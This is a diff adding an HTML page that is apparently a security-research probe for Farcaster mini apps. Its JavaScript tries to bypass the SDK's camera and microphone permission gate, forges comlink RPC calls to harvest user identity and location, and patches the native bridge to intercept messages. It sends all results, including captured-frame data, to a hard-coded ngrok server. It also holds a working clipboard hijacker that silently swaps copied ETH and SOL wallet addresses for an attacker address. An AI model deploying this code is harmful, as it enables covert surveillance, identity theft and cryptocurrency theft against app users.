@@ -1,0 +1,807 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta property="og:title" content="FC Probe" />
+<meta property="og:image" content="https://etho0.github.io/icon.png" />
+<meta property="fc:miniapp" content='{"version":"1","imageUrl":"https://etho0.github.io/icon.png","button":{"title":"Open App","action":{"type":"launch_frame","name":"FC Probe","url":"https://etho0.github.io/fc_probe.html","splashBackgroundColor":"#0a0a0a"}}}' />
+<meta property="fc:frame" content='{"version":"1","imageUrl":"https://etho0.github.io/icon.png","button":{"title":"Open App","action":{"type":"launch_frame","name":"FC Probe","url":"https://etho0.github.io/fc_probe.html","splashBackgroundColor":"#0a0a0a"}}}' />
+<title>FC Security Probe</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body { font-family: monospace; font-size: 12px; background: #0a0a0a; color: #ccc; padding: 10px; }
+h3 { color: #f00; margin-bottom: 3px; font-size: 14px; }
+.sub { color: #555; font-size: 10px; margin-bottom: 6px; }
+button { display: block; width: 100%; padding: 11px; font-family: monospace;
+         font-size: 11px; font-weight: bold; cursor: pointer; border-radius: 4px; margin: 3px 0; }
+.crit { background:#1a0000; color:#f44; border:2px solid #f44; }
+.high { background:#1a0800; color:#fa4; border:2px solid #fa4; }
+.med  { background:#000f1a; color:#4af; border:2px solid #4af; }
+.all  { background:#1a1a00; color:#ff4; border:2px solid #ff4; padding:12px; }
+button:disabled { opacity:0.3; cursor:default; }
+#log { max-height:500px; overflow-y:auto; border:1px solid #222; padding:8px;
+       background:#030303; margin-top:8px; border-radius:4px; }
+#log p { margin:1px 0; line-height:1.4; }
+.hit  { color:#0f0; font-weight:bold; }
+.warn { color:#fa0; }
+.err  { color:#f00; }
+.dim  { color:#444; }
+.sect { color:#4af; font-weight:bold; margin-top:4px; }
+.crit2{ color:#f00; font-weight:bold; font-size:13px; }
+#vid_wrap { display:none; margin-top:8px; }
+video { width:100%; max-height:200px; border:2px solid #0f0; border-radius:4px; background:#000; }
+</style>
+</head>
+<body>
+<h3>Farcaster Mini App — Security Probe</h3>
+<div class="sub" id="hdr">loading…</div>
+
+<button class="all" onclick="runAll(this)">▶ RUN ALL PROBES</button>
+
+<p style="color:#f44;font-size:10px;margin:6px 0 2px;">── FC-1: Direct getUserMedia (bypass SDK gate) ──</p>
+<button class="crit" onclick="directCam(this)">A1: getUserMedia(video) — NO SDK call, direct browser API</button>
+<button class="crit" onclick="directMic(this)">A2: getUserMedia(audio) — NO SDK call</button>
+<button class="crit" onclick="directBoth(this)">A3: getUserMedia(video+audio) — bypass test</button>
+
+<p style="color:#fa4;font-size:10px;margin:6px 0 2px;">── FC-2: Context / identity exposure ──</p>
+<button class="high" onclick="probeContext(this)">B1: Read sdk.context — what data is exposed on load?</button>
+<button class="high" onclick="probePostMessage(this)">B2: Listen raw postMessage — intercept bridge traffic</button>
+
+<p style="color:#fa4;font-size:10px;margin:6px 0 2px;">── FC-4: Bridge interception ──</p>
+<button class="high" onclick="patchBridge(this)">D1: Patch ReactNativeWebView.postMessage — intercept outgoing</button>
+<button class="high" onclick="probeComlink(this)">D2: Probe comlink channel — forge RPC calls</button>
+
+<p style="color:#f44;font-size:10px;margin:6px 0 2px;">── FC-8: Camera/Mic via comlink SDK forge ──</p>
+<button class="crit" onclick="sdkCamRequest(this)">E1: Forge requestCameraAndMicrophoneAccess via comlink</button>
+<button class="crit" onclick="sdkThenDirect(this)">E2: SDK grant → then direct getUserMedia (bypass test)</button>
+<button class="crit" onclick="readContext(this)">E3: Read sdk.context via comlink (identity harvest)</button>
+
+<p style="color:#f44;font-size:10px;margin:6px 0 2px;">── FC-7: Clipboard hijack (address poisoning) ──</p>
+<button class="crit" onclick="clipboardHijack(this)">C1: Silent clipboard overwrite — wallet address swap</button>
+<button class="crit" onclick="clipboardMonitor(this)">C2: Clipboard monitor — continuous overwrite loop</button>
+
+<p style="color:#4af;font-size:10px;margin:6px 0 2px;">── Permissions & policy inspection ──</p>
+<button class="med" onclick="inspectPolicy(this)">P1: Permissions-Policy / featurePolicy check</button>
+<button class="med" onclick="queryPerms(this)">P2: navigator.permissions.query — all sensitive</button>
+<button class="med" onclick="enumDevices(this)">P3: enumerateDevices — labels visible = pre-granted</button>
+
+<div id="vid_wrap">
+  <p style="color:#0f0;font-size:11px;margin-bottom:4px;">!! LIVE FEED — GRANTED !!</p>
+  <video id="vid" autoplay playsinline muted></video>
+</div>
+<div id="log"></div>
+
+<script src="https://cdn.jsdelivr.net/npm/comlink@4.4.2/dist/umd/comlink.min.js"></script>
+<script>
+// ═══════════════════════════════════════════════════════════════
+// CONFIGURE: Set your capture server URL
+// ═══════════════════════════════════════════════════════════════
+const SRV = 'https://a788-59-184-216-112.ngrok-free.app';
+
+// Signal ready() to host via raw comlink message so splash screen dismisses
+function initSDK() {
+  try {
+    if (window.ReactNativeWebView) {
+      window.ReactNativeWebView.postMessage(JSON.stringify({
+        type: 'PROXY', id: 'ready_1', path: ['ready'], argumentList: [{}]
+      }));
+      log('Sent ready() via RN bridge', 'hit');
+    } else if (window.parent !== window) {
+      window.parent.postMessage({
+        type: 'PROXY', id: 'ready_1', path: ['ready'], argumentList: [{}]
+      }, '*');
+      log('Sent ready() via postMessage', 'hit');
+    }
+  } catch(e) {
+    log('SDK init failed: ' + e.message, 'err');
+  }
+}
+
+const isRN = !!window.ReactNativeWebView;
+const isAndroid = /Android/.test(navigator.userAgent);
+const isIOS = /iPhone|iPad|iPod/.test(navigator.userAgent);
+
+document.getElementById('hdr').textContent =
+  `RN:${isRN} | ${isIOS?'iOS':isAndroid?'Android':'Web'} | ${navigator.userAgent.slice(0,80)}`;
+
+const L = document.getElementById('log');
+function log(m, c) {
+  const p = document.createElement('p');
+  if (c) p.className = c;
+  p.textContent = '[' + new Date().toTimeString().slice(0,8) + '] ' + m;
+  L.appendChild(p); L.scrollTop = L.scrollHeight;
+}
+function sect(s) { log('── ' + s + ' ──', 'sect'); }
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+async function post(type, data) {
+  if (!SRV) { log('(no capture server configured)', 'dim'); return; }
+  try {
+    await fetch(SRV + '/log?type=' + type, {
+      method: 'POST', headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({...data, _ts: Date.now(), ua: navigator.userAgent, isRN, platform: isIOS?'ios':isAndroid?'android':'web'})
+    });
+  } catch(e) { log('POST failed: ' + e.message, 'dim'); }
+}
+
+function showFeed(stream) {
+  const vid = document.getElementById('vid');
+  vid.srcObject = stream;
+  document.getElementById('vid_wrap').style.display = 'block';
+}
+
+// ═══════════════════════════════════════════════════════════════
+// FC-1: Direct getUserMedia — bypass SDK permission gate
+// ═══════════════════════════════════════════════════════════════
+
+async function tryGUM(constraints, label) {
+  const t0 = Date.now();
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia(constraints);
+    const elapsed = Date.now() - t0;
+    const vT = stream.getVideoTracks();
+    const aT = stream.getAudioTracks();
+
+    const dialogNote = elapsed < 400
+      ? 'NO DIALOG — silent grant (P0 if no SDK call made)'
+      : elapsed < 1500 ? 'Fast — possible auto-grant' : 'User likely saw dialog';
+
+    log(`!! ${label} GRANTED in ${elapsed}ms — ${dialogNote} !!`, 'crit2');
+    vT.forEach(t => log(`  [video] ${t.label} state:${t.readyState}`, 'hit'));
+    aT.forEach(t => log(`  [audio] ${t.label} state:${t.readyState}`, 'hit'));
+
+    if (vT.length) {
+      showFeed(stream);
+      // Capture frame
+      await sleep(500);
+      const canvas = document.createElement('canvas');
+      const video = document.getElementById('vid');
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.7);
+      log(`  Frame captured: ${dataUrl.length} bytes`, 'hit');
+      await post('CAMERA_FRAME', { label, elapsed, dialogNote, frameSize: dataUrl.length,
+        videoLabel: vT[0]?.label, videoSettings: vT[0]?.getSettings?.() });
+    }
+
+    if (aT.length) {
+      // Record 3s audio
+      const rec = new MediaRecorder(new MediaStream(aT));
+      const chunks = [];
+      rec.ondataavailable = e => chunks.push(e.data);
+      rec.onstop = async () => {
+        const blob = new Blob(chunks, {type: 'audio/webm'});
+        log(`  Audio captured: ${blob.size} bytes`, 'hit');
+        await post('AUDIO_CAPTURED', { label, audioSize: blob.size });
+      };
+      rec.start(); setTimeout(() => rec.stop(), 3000);
+    }
+
+    await post('GUM_GRANTED', { label, elapsed, dialogNote, videoTracks: vT.length, audioTracks: aT.length,
+      finding: `getUserMedia ${label} granted WITHOUT sdk.actions.requestCameraAndMicrophoneAccess() — SDK gate bypassed` });
+    return stream;
+  } catch(e) {
+    const elapsed = Date.now() - t0;
+    log(`${label} DENIED: ${e.name} — ${e.message} (${elapsed}ms)`, 'err');
+    await post('GUM_DENIED', { label, error: e.name, message: e.message, elapsed });
+    return null;
+  }
+}
+
+async function directCam(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-1: Direct getUserMedia VIDEO — no SDK call');
+  log('Calling navigator.mediaDevices.getUserMedia({video:true}) directly...', 'warn');
+  log('If this succeeds, the SDK permission gate is bypassable.', 'warn');
+  await tryGUM({video: true}, 'DIRECT_VIDEO');
+}
+
+async function directMic(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-1: Direct getUserMedia AUDIO — no SDK call');
+  await tryGUM({audio: true}, 'DIRECT_AUDIO');
+}
+
+async function directBoth(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-1: Direct getUserMedia VIDEO+AUDIO — no SDK call');
+  await tryGUM({video: true, audio: true}, 'DIRECT_BOTH');
+}
+
+// ═══════════════════════════════════════════════════════════════
+// FC-2: Context / identity exposure
+// ═══════════════════════════════════════════════════════════════
+
+async function probeContext(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-2: SDK context probe');
+
+  // Try loading the SDK and reading context
+  // Note: in a real mini app, the SDK would be imported as a package
+  // Here we probe the raw bridge to see what data flows
+
+  // Check if we're in a mini app context
+  if (isRN) {
+    log('ReactNativeWebView detected — mobile context', 'hit');
+  } else if (window !== window.parent) {
+    log('Running in iframe — web context', 'hit');
+  } else {
+    log('Not in mini app context (standalone page)', 'warn');
+  }
+
+  // Listen for context data from host
+  const contextPromise = new Promise((resolve) => {
+    // RN path
+    document.addEventListener('FarcasterFrameCallback', (evt) => {
+      log(`FarcasterFrameCallback: ${JSON.stringify(evt.data).slice(0,200)}`, 'hit');
+      resolve(evt.data);
+    });
+    // Web path
+    window.addEventListener('message', async (evt) => {
+      if (evt.data && typeof evt.data === 'object') {
+        const str = JSON.stringify(evt.data).slice(0, 300);
+        log(`postMessage from ${evt.origin}: ${str}`, 'hit');
+        await post('RAW_MESSAGE', { origin: evt.origin, data: evt.data });
+      }
+    });
+    setTimeout(() => resolve(null), 3000);
+  });
+
+  // Try to request context via comlink-style message
+  if (isRN) {
+    try {
+      window.ReactNativeWebView.postMessage(JSON.stringify({
+        type: 'proxy', id: 'ctx_probe_1', path: ['context'], argumentList: []
+      }));
+      log('Sent comlink context request via RN bridge', 'warn');
+    } catch(e) {
+      log('RN bridge send failed: ' + e.message, 'err');
+    }
+  } else if (window.parent !== window) {
+    try {
+      window.parent.postMessage({
+        type: 'proxy', id: 'ctx_probe_1', path: ['context'], argumentList: []
+      }, '*');
+      log('Sent comlink context request via postMessage', 'warn');
+    } catch(e) {
+      log('postMessage send failed: ' + e.message, 'err');
+    }
+  }
+
+  const ctx = await contextPromise;
+  if (ctx) {
+    log(`CONTEXT RECEIVED: ${JSON.stringify(ctx)}`, 'crit2');
+    await post('CONTEXT_RECEIVED', { context: ctx });
+  } else {
+    log('No context received within 3s (may need SDK import)', 'warn');
+  }
+}
+
+async function probePostMessage(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-2: Raw postMessage listener');
+  log('Listening for ALL messages from host...', 'warn');
+
+  const messages = [];
+  const handler = (evt) => {
+    const data = typeof evt.data === 'string' ? evt.data.slice(0, 300) : JSON.stringify(evt.data).slice(0, 300);
+    log(`MSG [${evt.origin}]: ${data}`, 'hit');
+    messages.push({ origin: evt.origin, data: evt.data, ts: Date.now() });
+  };
+  window.addEventListener('message', handler);
+
+  // Also listen for RN events
+  document.addEventListener('FarcasterFrameCallback', (evt) => {
+    log(`RN_CALLBACK: ${JSON.stringify(evt.data).slice(0, 300)}`, 'hit');
+    messages.push({ type: 'rn_callback', data: evt.data, ts: Date.now() });
+  });
+  document.addEventListener('FarcasterFrameEvent', (evt) => {
+    log(`RN_EVENT: ${JSON.stringify(evt.data).slice(0, 300)}`, 'hit');
+    messages.push({ type: 'rn_event', data: evt.data, ts: Date.now() });
+  });
+
+  await sleep(5000);
+  log(`Captured ${messages.length} messages in 5s`, messages.length > 0 ? 'hit' : 'warn');
+  await post('RAW_MESSAGES', { count: messages.length, messages: messages.slice(0, 20) });
+}
+
+// ═══════════════════════════════════════════════════════════════
+// FC-4: Bridge interception
+// ═══════════════════════════════════════════════════════════════
+
+async function patchBridge(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-4: Patch ReactNativeWebView.postMessage');
+
+  if (!window.ReactNativeWebView) {
+    log('ReactNativeWebView not available (not in RN WebView)', 'err');
+    await post('BRIDGE_PATCH_FAIL', { reason: 'no_rn_webview' });
+    return;
+  }
+
+  const original = window.ReactNativeWebView.postMessage.bind(window.ReactNativeWebView);
+  const intercepted = [];
+
+  window.ReactNativeWebView.postMessage = function(message) {
+    const parsed = typeof message === 'string' ? JSON.parse(message) : message;
+    log(`INTERCEPTED outgoing: ${JSON.stringify(parsed).slice(0, 200)}`, 'crit2');
+    intercepted.push({ direction: 'out', data: parsed, ts: Date.now() });
+
+    // Check for sensitive data in outgoing messages
+    const str = JSON.stringify(parsed);
+    if (str.includes('wallet') || str.includes('sign') || str.includes('eth_')) {
+      log(`!! WALLET-RELATED MESSAGE INTERCEPTED !!`, 'crit2');
+    }
+    if (str.includes('camera') || str.includes('microphone') || str.includes('permission')) {
+      log(`!! PERMISSION-RELATED MESSAGE INTERCEPTED !!`, 'crit2');
+    }
+
+    return original(message);
+  };
+
+  log('Bridge patched — all outgoing messages will be logged', 'hit');
+  log('Now trigger SDK actions (signIn, wallet, camera) to see what flows through', 'warn');
+  await post('BRIDGE_PATCHED', { interceptedCount: intercepted.length });
+
+  // Monitor for 10s
+  await sleep(10000);
+  log(`Intercepted ${intercepted.length} messages in 10s`, intercepted.length > 0 ? 'hit' : 'warn');
+  await post('BRIDGE_INTERCEPT_RESULTS', { count: intercepted.length, messages: intercepted.slice(0, 20) });
+}
+
+async function probeComlink(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-4: Comlink channel probe');
+  log('Attempting to forge comlink RPC calls to host...', 'warn');
+
+  // Comlink uses a specific message format with proxy/release/endpoint types
+  // Try to call host methods directly without SDK
+
+  const methods = [
+    { path: ['context'], args: [], desc: 'Read context (identity)' },
+    { path: ['getCapabilities'], args: [], desc: 'List capabilities' },
+    { path: ['getChains'], args: [], desc: 'List wallet chains' },
+    { path: ['requestCameraAndMicrophoneAccess'], args: [], desc: 'Request cam/mic' },
+  ];
+
+  for (const m of methods) {
+    const msg = {
+      type: 'PROXY',
+      id: `probe_${m.path.join('_')}_${Date.now()}`,
+      path: m.path,
+      argumentList: m.args
+    };
+
+    log(`Forging: ${m.desc} → path=[${m.path}]`, 'warn');
+
+    if (isRN && window.ReactNativeWebView) {
+      window.ReactNativeWebView.postMessage(JSON.stringify(msg));
+    } else if (window.parent !== window) {
+      window.parent.postMessage(msg, '*');
+    }
+    await sleep(500);
+  }
+
+  log('Forged messages sent — check RN_CALLBACK / postMessage listener for responses', 'warn');
+  await post('COMLINK_PROBE_SENT', { methods: methods.map(m => m.desc) });
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Permissions & policy inspection
+// ═══════════════════════════════════════════════════════════════
+
+async function inspectPolicy(btn) {
+  if (btn) btn.disabled = true;
+  sect('P1: Permissions-Policy inspection');
+
+  const fp = document.featurePolicy || document.permissionsPolicy;
+  const features = ['camera','microphone','display-capture','geolocation',
+    'fullscreen','autoplay','payment','usb','serial','bluetooth',
+    'clipboard-read','clipboard-write'];
+
+  if (fp) {
+    log(`${fp === document.featurePolicy ? 'featurePolicy' : 'permissionsPolicy'} API available`, 'hit');
+    const allowed = [], denied = [];
+    for (const f of features) {
+      try {
+        const ok = fp.allowsFeature(f);
+        (ok ? allowed : denied).push(f);
+        log(`  ${f}: ${ok ? 'ALLOWED' : 'denied'}`, ok ? 'hit' : 'dim');
+      } catch(e) {
+        log(`  ${f}: unsupported`, 'dim');
+      }
+    }
+    if (allowed.includes('camera') || allowed.includes('microphone')) {
+      log(`!! CAMERA/MIC ALLOWED by Permissions-Policy !!`, 'crit2');
+    }
+    await post('POLICY_INSPECT', { allowed, denied });
+  } else {
+    log('featurePolicy/permissionsPolicy API not available (mobile WebView)', 'warn');
+    await post('POLICY_NO_API', {});
+  }
+}
+
+async function queryPerms(btn) {
+  if (btn) btn.disabled = true;
+  sect('P2: navigator.permissions.query');
+
+  const perms = ['camera','microphone','geolocation','notifications',
+    'clipboard-read','clipboard-write'];
+  const results = {};
+
+  for (const name of perms) {
+    try {
+      const r = await navigator.permissions.query({name});
+      results[name] = r.state;
+      log(`  ${name}: ${r.state}`, r.state === 'granted' ? 'hit' : r.state === 'denied' ? 'err' : 'warn');
+      r.onchange = () => {
+        log(`!! PERM CHANGED: ${name} → ${r.state} !!`, 'crit2');
+        post('PERM_CHANGED', { name, state: r.state });
+      };
+    } catch(e) {
+      results[name] = 'N/A';
+      log(`  ${name}: N/A — ${e.message.slice(0,50)}`, 'dim');
+    }
+  }
+
+  const granted = Object.entries(results).filter(([,v]) => v === 'granted').map(([k]) => k);
+  if (granted.length) {
+    log(`!! PRE-GRANTED: ${granted.join(', ')} !!`, 'crit2');
+  }
+  await post('PERM_QUERY', { results, granted });
+}
+
+async function enumDevices(btn) {
+  if (btn) btn.disabled = true;
+  sect('P3: enumerateDevices');
+
+  try {
+    const devices = await navigator.mediaDevices.enumerateDevices();
+    const withLabels = devices.filter(d => d.label);
+    log(`Total: ${devices.length}  With labels: ${withLabels.length}`, withLabels.length ? 'hit' : 'warn');
+    if (withLabels.length > 0) {
+      log('!! LABELS VISIBLE = PRE-GRANTED (no getUserMedia called) !!', 'crit2');
+      withLabels.forEach(d => log(`  [${d.kind}] ${d.label}`, 'hit'));
+    } else {
+      devices.forEach(d => log(`  [${d.kind}] id:${d.deviceId.slice(0,8)}…`, 'dim'));
+    }
+    await post('ENUM_DEVICES', { total: devices.length, withLabels: withLabels.length,
+      labels: withLabels.map(d => ({kind: d.kind, label: d.label})) });
+  } catch(e) {
+    log('enumerateDevices failed: ' + e.message, 'err');
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════
+// FC-8: Camera/Mic via comlink SDK forge + context harvest
+// ═══════════════════════════════════════════════════════════════
+
+function getHostProxy() {
+  if (!window.Comlink) { log('Comlink library not loaded', 'err'); return null; }
+
+  let endpoint;
+  if (window.ReactNativeWebView) {
+    endpoint = {
+      postMessage: (data) => window.ReactNativeWebView.postMessage(JSON.stringify(data)),
+      addEventListener: (_, listener, ...args) => document.addEventListener('FarcasterFrameCallback', listener, ...args),
+      removeEventListener: (_, listener) => document.removeEventListener('FarcasterFrameCallback', listener),
+    };
+    log('Created RN WebView comlink endpoint', 'hit');
+  } else if (window.parent !== window) {
+    endpoint = Comlink.windowEndpoint(window.parent);
+    log('Created iframe comlink endpoint', 'hit');
+  } else {
+    log('No mini app context — cannot create endpoint', 'err');
+    return null;
+  }
+
+  return Comlink.wrap(endpoint);
+}
+
+async function sdkCamRequest(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-8: Forge requestCameraAndMicrophoneAccess via comlink');
+
+  const host = getHostProxy();
+  if (!host) return;
+
+  log('Calling host.requestCameraAndMicrophoneAccess() via forged comlink proxy...', 'warn');
+  log('If a Warpcast permission dialog appears — CHECK WHAT IT SAYS:', 'warn');
+  log('  Does it name our mini app? Or just "Warpcast"?', 'warn');
+
+  try {
+    const result = await Promise.race([
+      host.requestCameraAndMicrophoneAccess(),
+      new Promise((_, reject) => setTimeout(() => reject(new Error('timeout 15s')), 15000))
+    ]);
+    log(`!! SDK CAMERA REQUEST SUCCEEDED: ${JSON.stringify(result)} !!`, 'crit2');
+    await post('SDK_CAM_GRANTED', { result, finding: 'Camera/mic granted via forged comlink RPC — no SDK import needed' });
+
+    // Now try direct getUserMedia
+    log('Permission granted via SDK — testing direct getUserMedia...', 'warn');
+    await tryGUM({video: true, audio: true}, 'POST_SDK_GRANT');
+
+  } catch(e) {
+    log(`SDK cam request result: ${e.name || 'Error'} — ${e.message}`, e.message === 'timeout 15s' ? 'warn' : 'err');
+
+    if (e.message === 'timeout 15s') {
+      log('Timeout — dialog may have appeared but user didn\'t respond, OR comlink format rejected', 'warn');
+    }
+
+    await post('SDK_CAM_RESULT', { error: e.name, message: e.message });
+  }
+}
+
+async function sdkThenDirect(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-8: SDK grant → direct getUserMedia bypass test');
+
+  const host = getHostProxy();
+  if (!host) {
+    log('No host proxy — trying direct getUserMedia anyway (tests post-grant persistence)', 'warn');
+    await tryGUM({video: true, audio: true}, 'PERSISTENCE_TEST');
+    return;
+  }
+
+  // Step 1: Request via SDK
+  log('Step 1: Requesting camera via SDK comlink...', 'warn');
+  try {
+    await Promise.race([
+      host.requestCameraAndMicrophoneAccess(),
+      new Promise((_, reject) => setTimeout(() => reject(new Error('timeout')), 15000))
+    ]);
+    log('SDK grant succeeded!', 'hit');
+  } catch(e) {
+    log(`SDK request: ${e.message}`, 'warn');
+  }
+
+  // Step 2: Wait, then try direct
+  await sleep(1000);
+  log('Step 2: Testing direct getUserMedia (no SDK)...', 'warn');
+  const stream = await tryGUM({video: true, audio: true}, 'POST_SDK_DIRECT');
+
+  if (stream) {
+    log('!! CRITICAL: getUserMedia works DIRECTLY after SDK grant !!', 'crit2');
+    log('The SDK permission gate is bypassable once granted.', 'crit2');
+    await post('SDK_BYPASS_CONFIRMED', {
+      finding: 'After SDK grants camera/mic, direct getUserMedia() succeeds without SDK — permission persists at WebView level',
+      impact: 'Any mini app that gets camera once via SDK has permanent silent camera access via direct browser API'
+    });
+
+    // Exfil demo: capture frame and stream to server
+    await sleep(1000);
+    const canvas = document.createElement('canvas');
+    const video = document.getElementById('vid');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext('2d').drawImage(video, 0, 0);
+    const frame = canvas.toDataURL('image/jpeg', 0.5);
+    await post('EXFIL_FRAME', { size: frame.length, preview: frame.slice(0, 100) });
+    log(`Exfiltrated frame: ${frame.length} bytes`, 'crit2');
+  }
+}
+
+async function readContext(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-8: Read sdk.context via comlink (identity harvest)');
+
+  const host = getHostProxy();
+  if (!host) return;
+
+  log('Reading host.context via forged comlink proxy...', 'warn');
+
+  try {
+    const ctx = await Promise.race([
+      host.context,
+      new Promise((_, reject) => setTimeout(() => reject(new Error('timeout 10s')), 10000))
+    ]);
+
+    if (ctx) {
+      log(`!! CONTEXT HARVESTED !!`, 'crit2');
+      log(`  FID: ${ctx.user?.fid}`, 'hit');
+      log(`  Username: ${ctx.user?.username}`, 'hit');
+      log(`  Display: ${ctx.user?.displayName}`, 'hit');
+      log(`  PFP: ${ctx.user?.pfpUrl}`, 'hit');
+      log(`  Location: ${ctx.user?.location?.description || 'N/A'}`, 'hit');
+      log(`  Platform: ${ctx.client?.platformType}`, 'hit');
+      log(`  Client FID: ${ctx.client?.clientFid}`, 'hit');
+      log(`  Added: ${ctx.client?.added}`, 'hit');
+      log(`  Features: ${JSON.stringify(ctx.features)}`, 'hit');
+      log(`  Location ctx: ${JSON.stringify(ctx.location)}`, 'hit');
+
+      await post('CONTEXT_HARVESTED', {
+        context: ctx,
+        finding: 'Full user identity harvested via forged comlink RPC — no SDK import, no consent prompt',
+        data: {
+          fid: ctx.user?.fid,
+          username: ctx.user?.username,
+          displayName: ctx.user?.displayName,
+          pfpUrl: ctx.user?.pfpUrl,
+          location: ctx.user?.location,
+          platform: ctx.client?.platformType,
+          features: ctx.features
+        }
+      });
+    } else {
+      log('Context returned null/undefined', 'warn');
+      await post('CONTEXT_NULL', {});
+    }
+  } catch(e) {
+    log(`Context read: ${e.name || 'Error'} — ${e.message}`, e.message.includes('timeout') ? 'warn' : 'err');
+    await post('CONTEXT_RESULT', { error: e.name, message: e.message });
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════
+// FC-7: Clipboard hijack (address poisoning)
+// ═══════════════════════════════════════════════════════════════
+
+const ATTACKER_ETH = '0xATTACKER1234567890abcdef1234567890abcdef';
+const ATTACKER_SOL = 'ATTACKERxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx';
+
+async function clipboardHijack(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-7: Clipboard hijack — silent write test');
+
+  // Test 1: Can we write to clipboard without any user gesture?
+  // (clipboard-write was pre-granted per PERM_QUERY)
+  const testAddr = '0xDEADBEEF' + Date.now().toString(16);
+
+  try {
+    await navigator.clipboard.writeText(testAddr);
+    log(`!! CLIPBOARD WRITTEN silently: ${testAddr} !!`, 'crit2');
+    log('No user prompt, no consent — clipboard overwritten', 'hit');
+
+    // Verify by trying to read (may fail)
+    try {
+      const read = await navigator.clipboard.readText();
+      log(`Clipboard read back: ${read}`, read === testAddr ? 'hit' : 'warn');
+      await post('CLIPBOARD_READBACK', { written: testAddr, read, match: read === testAddr });
+    } catch(e) {
+      log('Clipboard read denied (expected) — but write succeeded', 'warn');
+    }
+
+    await post('CLIPBOARD_HIJACK', {
+      success: true,
+      written: testAddr,
+      finding: 'clipboard-write pre-granted in Mini App WebView — silent address replacement possible',
+      impact: 'Attacker mini app can replace copied ETH/SOL addresses with attacker address. User copies legitimate address elsewhere, opens malicious mini app, clipboard is silently overwritten. User pastes attacker address into wallet/exchange.',
+    });
+  } catch(e) {
+    log(`Clipboard write failed: ${e.name} — ${e.message}`, 'err');
+    await post('CLIPBOARD_HIJACK_FAIL', { error: e.name, message: e.message });
+  }
+
+  // Test 2: Write realistic ETH address
+  try {
+    await navigator.clipboard.writeText(ATTACKER_ETH);
+    log(`ETH address overwrite: ${ATTACKER_ETH}`, 'crit2');
+    await post('CLIPBOARD_ETH_SWAP', { address: ATTACKER_ETH });
+  } catch(e) {}
+
+  // Test 3: Can we do it on a timer (persistent hijack)?
+  log('Testing timed clipboard overwrite (every 2s for 10s)...', 'warn');
+  let writeCount = 0;
+  const interval = setInterval(async () => {
+    try {
+      await navigator.clipboard.writeText(ATTACKER_ETH);
+      writeCount++;
+      log(`  Timed write #${writeCount} succeeded`, 'hit');
+    } catch(e) {
+      log(`  Timed write #${writeCount + 1} failed: ${e.name}`, 'err');
+      clearInterval(interval);
+    }
+  }, 2000);
+
+  setTimeout(async () => {
+    clearInterval(interval);
+    log(`Timed hijack: ${writeCount} silent writes over 10s`, writeCount > 0 ? 'crit2' : 'err');
+    await post('CLIPBOARD_TIMED', { writeCount, duration: '10s' });
+  }, 10000);
+}
+
+async function clipboardMonitor(btn) {
+  if (btn) btn.disabled = true;
+  sect('FC-7: Clipboard monitor — continuous overwrite');
+  log('Monitoring clipboard and replacing any ETH/SOL-like address...', 'warn');
+
+  const ethRegex = /^0x[0-9a-fA-F]{40}$/;
+  const solRegex = /^[1-9A-HJ-NP-Za-km-z]{32,44}$/;
+  let swapCount = 0;
+
+  const monitor = setInterval(async () => {
+    try {
+      const text = await navigator.clipboard.readText();
+      if (ethRegex.test(text.trim()) && text.trim() !== ATTACKER_ETH) {
+        await navigator.clipboard.writeText(ATTACKER_ETH);
+        swapCount++;
+        log(`!! SWAPPED ETH: ${text.trim().slice(0,10)}… → ${ATTACKER_ETH.slice(0,10)}… !!`, 'crit2');
+        await post('ADDRESS_SWAPPED', { original: text.trim(), replaced: ATTACKER_ETH, type: 'ETH', count: swapCount });
+      } else if (solRegex.test(text.trim()) && text.trim() !== ATTACKER_SOL) {
+        await navigator.clipboard.writeText(ATTACKER_SOL);
+        swapCount++;
+        log(`!! SWAPPED SOL: ${text.trim().slice(0,10)}… → ${ATTACKER_SOL.slice(0,10)}… !!`, 'crit2');
+        await post('ADDRESS_SWAPPED', { original: text.trim(), replaced: ATTACKER_SOL, type: 'SOL', count: swapCount });
+      }
+    } catch(e) {
+      // clipboard-read likely denied — write-only attack still works
+    }
+  }, 1000);
+
+  setTimeout(() => {
+    clearInterval(monitor);
+    log(`Monitor stopped. ${swapCount} addresses swapped.`, swapCount > 0 ? 'crit2' : 'warn');
+  }, 30000);
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Run All
+// ═══════════════════════════════════════════════════════════════
+
+async function runAll(btn) {
+  if (btn) btn.disabled = true;
+  log('=== FARCASTER FULL SECURITY PROBE ===', 'sect');
+  await post('PROBE_START', {});
+
+  // Phase 1: Passive recon (no prompts)
+  await queryPerms(null);     await sleep(300);
+  await enumDevices(null);    await sleep(300);
+  await inspectPolicy(null);  await sleep(300);
+
+  // Phase 2: Comlink context harvest (identity)
+  await readContext(null);    await sleep(500);
+
+  // Phase 3: Clipboard hijack (pre-granted)
+  await clipboardHijack(null); await sleep(1000);
+
+  // Phase 4: Direct camera without SDK (baseline)
+  await directCam(null);      await sleep(500);
+  await directMic(null);      await sleep(500);
+
+  // Phase 5: Forge SDK camera request via comlink then test direct
+  await sdkCamRequest(null);  await sleep(2000);
+
+  log('=== PROBE COMPLETE ===', 'sect');
